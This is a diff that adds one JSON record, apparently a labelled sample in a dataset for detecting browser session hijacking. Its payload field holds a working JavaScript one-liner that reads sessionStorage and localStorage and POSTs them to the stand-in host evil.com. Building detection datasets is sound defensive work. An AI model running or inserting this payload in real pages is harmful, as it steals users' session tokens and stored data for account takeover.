@@ -1,0 +1,11 @@
+{
+  "trace_id": "advanced_session_storage_exfil_0",
+  "preset": "session_storage_exfil",
+  "description": "Exfiltrate sessionStorage + localStorage",
+  "category": "session_hijack",
+  "payload": "var data=JSON.stringify({session:sessionStorage,local:localStorage});fetch(\"https://evil.com/data\",{method:\"POST\",body:data})",
+  "payload_hash": "95435c31a1dc1e4a9e56bebf918893e7dc80084685023fa4f2fabce0580c9065",
+  "generated_at": "2026-12-27T06:55:58.264327+00:00",
+  "runtime": "v8_chrome",
+  "label": 1
+}
